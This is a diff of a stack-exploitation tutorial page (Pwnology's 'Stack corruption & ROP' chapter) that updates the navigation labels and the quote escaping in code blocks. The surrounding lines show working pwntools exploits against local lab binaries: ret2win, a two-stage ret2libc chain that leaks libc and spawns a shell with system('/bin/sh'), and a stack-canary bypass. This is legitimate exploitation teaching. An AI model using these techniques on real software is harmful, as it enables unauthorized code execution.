@@ -36,7 +36,7 @@
     <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
       <label class="nav-filter-label" for="nav-filter">Find a page</label>
       <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
-      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link active" href="stack.html" aria-current="page"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span><small>Chapter 1</small></a><a class="nav-link active" href="stack.html" aria-current="page"><span>Stack corruption &amp; ROP</span><small>Chapter 2</small></a><a class="nav-link" href="format-string.html"><span>Format strings</span><small>Chapter 3</small></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span><small>Chapter 4</small></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span><small>Chapter 5</small></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span><small>Practice</small></a><a class="nav-link" href="capstone.html"><span>Capstone: stripped PIE</span><small>Capstone</small></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
       <div class="sidebar-note"><strong>Stuck on a crash?</strong><br>Open the chapter, inspect the target, then ask for a hint.</div>
     </aside>
     <main class="content" id="content">
@@ -66,13 +66,13 @@
 <p>Build and inspect it:</p>
 <div class="highlight"><pre><span></span><code><span class="nb">cd</span><span class="w"> </span>labs<span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span>make<span class="w"> </span>bin/ret2win<span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="nb">cd</span><span class="w"> </span>..
 pwn<span class="w"> </span>checksec<span class="w"> </span>labs/bin/ret2win
-objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </span>intel<span class="w"> </span>labs/bin/ret2win<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;/&lt;vuln&gt;:/,/^$/p&#39;</span>
+objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </span>intel<span class="w"> </span>labs/bin/ret2win<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-n<span class="w"> </span><span class="s1">'/&lt;vuln&gt;:/,/^$/p'</span>
 </code></pre></div>
 
 <h3 id="read-the-relevant-disassembly">Read the relevant disassembly<a class="headerlink" href="#read-the-relevant-disassembly" title="Permanent link">&para;</a></h3>
 <p>You do not need to understand every instruction. Find the prologue, the buffer's offset, and the return sequence:</p>
 <div class="highlight"><pre><span></span><code><span class="nl">vuln:</span>
-<span class="w">    </span><span class="nf">push</span><span class="w"> </span><span class="no">rbp</span><span class="w">                 </span><span class="c1"># Save the caller&#39;s frame pointer.</span>
+<span class="w">    </span><span class="nf">push</span><span class="w"> </span><span class="no">rbp</span><span class="w">                 </span><span class="c1"># Save the caller's frame pointer.</span>
 <span class="w">    </span><span class="nf">mov</span><span class="w">  </span><span class="no">rbp</span><span class="p">,</span><span class="w"> </span><span class="no">rsp</span><span class="w">            </span><span class="c1"># Establish this frame.</span>
 <span class="w">    </span><span class="nf">sub</span><span class="w">  </span><span class="no">rsp</span><span class="p">,</span><span class="w"> </span><span class="mi">0x20</span><span class="w">           </span><span class="c1"># Reserve 32 bytes for buf.</span>
 <span class="w">    </span><span class="na">...</span>
@@ -87,16 +87,16 @@ objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </sp
 <p>The exploit is three words of logic:</p>
 <div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
 
-<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/ret2win&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./labs/bin/ret2win'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
 
 <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>       <span class="c1"># Reach saved RIP.</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>       <span class="c1"># Reach saved RIP.</span>
     <span class="n">ret</span><span class="p">,</span>             <span class="c1"># Align the stack; see below.</span>
-    <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>     <span class="c1"># vuln&#39;s ret jumps here.</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>     <span class="c1"># vuln's ret jumps here.</span>
 <span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Send your name:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Send your name:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
 <span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
 </code></pre></div>
 
@@ -161,12 +161,12 @@ objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </sp
 </table>
 <p>Find gadgets with pwntools:</p>
 <div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
-<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'pop rdi'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
 </code></pre></div>
 
 <p>Or inspect externally:</p>
-<div class="highlight"><pre><span></span><code>ROPgadget<span class="w"> </span>--binary<span class="w"> </span>labs/bin/ret2libc<span class="w"> </span>--only<span class="w"> </span><span class="s1">&#39;pop|ret&#39;</span>
+<div class="highlight"><pre><span></span><code>ROPgadget<span class="w"> </span>--binary<span class="w"> </span>labs/bin/ret2libc<span class="w"> </span>--only<span class="w"> </span><span class="s1">'pop|ret'</span>
 </code></pre></div>
 
 <p>Gadgets in the main executable are stable under ASLR only for non-PIE builds. For PIE, find their offsets and add the leaked PIE base. Libc gadgets likewise use libc-relative offsets. Modern GCC may omit the usual CSU gadgets, so this lab links <code>src/gadgets.S</code> to supply an explicit <code>pop rdi; ret</code>; real challenges require using whatever gadgets are actually present.</p>
@@ -181,18 +181,18 @@ objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </sp
     B-&gt;&gt;L: Resolve/read puts address
     L--&gt;&gt;E: Leaked puts pointer
     E-&gt;&gt;E: libc_base = leak - puts offset
-    E-&gt;&gt;B: Second overflow: system(&#39;/bin/sh&#39;)
+    E-&gt;&gt;B: Second overflow: system('/bin/sh')
     B-&gt;&gt;L: Execute rebased libc chain
 </code></pre></div>
 
 <h3 id="stage-1-leak-a-resolved-function">Stage 1: leak a resolved function<a class="headerlink" href="#stage-1-leak-a-resolved-function" title="Permanent link">&para;</a></h3>
 <p>The lab's overflow offset is 72: a 64-byte buffer plus saved <code>RBP</code>.</p>
 <div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
-<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'pop rdi'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
 
 <span class="n">stage1</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
     <span class="n">pop_rdi</span><span class="p">,</span>
     <span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span>
     <span class="n">ret</span><span class="p">,</span>
@@ -200,21 +200,21 @@ objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </sp
     <span class="n">ret</span><span class="p">,</span>           <span class="c1"># Re-enter vuln with its normal stack alignment.</span>
     <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">vuln</span><span class="p">,</span>  <span class="c1"># Get a second input instead of exiting.</span>
 <span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Stage input:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">stage1</span><span class="p">)</span>
-<span class="n">puts_address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">keepends</span><span class="o">=</span><span class="kc">False</span><span class="p">)[:</span><span class="mi">8</span><span class="p">]</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Stage input:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">stage1</span><span class="p">)</span>
+<span class="n">puts_address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">keepends</span><span class="o">=</span><span class="kc">False</span><span class="p">)[:</span><span class="mi">8</span><span class="p">]</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'</span><span class="se">\0</span><span class="s1">'</span><span class="p">))</span>
 </code></pre></div>
 
 <p><code>puts</code> treats the GOT entry as a C string, so it prints the pointer's nonzero little-endian bytes until a NUL. This is a convenient leak, not a general exact 8-byte read. <code>printf('%s', got)</code> has the same limitation; a real <code>write(1, got, 8)</code> leak is cleaner when available.</p>
 <h3 id="stage-2-derive-libc-addresses">Stage 2: derive libc addresses<a class="headerlink" href="#stage-2-derive-libc-addresses" title="Permanent link">&para;</a></h3>
 <p>The offsets must come from the exact target libc:</p>
 <div class="highlight"><pre><span></span><code><span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">puts_address</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
-<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">'/bin/sh</span><span class="se">\0</span><span class="s1">'</span><span class="p">))</span>
 <span class="n">libc_rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
-<span class="n">libc_pop_rdi</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
-<span class="n">libc_ret</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">libc_pop_rdi</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'pop rdi'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">libc_ret</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
 
 <span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
     <span class="n">libc_pop_rdi</span><span class="p">,</span>
     <span class="n">bin_sh</span><span class="p">,</span>
     <span class="n">libc_ret</span><span class="p">,</span>
@@ -222,7 +222,7 @@ objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </sp
     <span class="n">libc_ret</span><span class="p">,</span>
     <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">exit</span><span class="p">,</span>  <span class="c1"># Do not return into uncontrolled stack data.</span>
 <span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Stage input:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">stage2</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Stage input:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">stage2</span><span class="p">)</span>
 <span class="n">io</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
 </code></pre></div>
 
@@ -253,9 +253,9 @@ python3<span class="w"> </span>labs/exploits/ret2libc.py<span class="w"> </span>
 <p>The <code>canary</code> lab first exposes a format-string leak, then permits an overflow. Its solver sends a positional <code>%p</code>, recovers the canary, and writes it back unchanged:</p>
 <div class="highlight"><pre><span></span><code><span class="n">canary</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(),</span> <span class="mi">16</span><span class="p">)</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
     <span class="n">canary</span><span class="p">,</span>       <span class="c1"># Exact original value at its original slot.</span>
-    <span class="sa">b</span><span class="s1">&#39;B&#39;</span> <span class="o">*</span> <span class="mi">8</span><span class="p">,</span>     <span class="c1"># Saved RBP.</span>
+    <span class="sa">b</span><span class="s1">'B'</span> <span class="o">*</span> <span class="mi">8</span><span class="p">,</span>     <span class="c1"># Saved RBP.</span>
     <span class="n">ret</span><span class="p">,</span>
     <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>
 <span class="p">)</span>
@@ -283,7 +283,7 @@ python3<span class="w"> </span>labs/exploits/canary.py<span class="w"> </span><s
 <p>In pwndbg:</p>
 <div class="highlight"><pre><span></span><code>break vuln
 run
-# Step to the vulnerable function&#39;s ret, then inspect the future chain.
+# Step to the vulnerable function's ret, then inspect the future chain.
 x/20gx $rsp
 ni
 # At pop rdi: verify the next word is the intended argument.
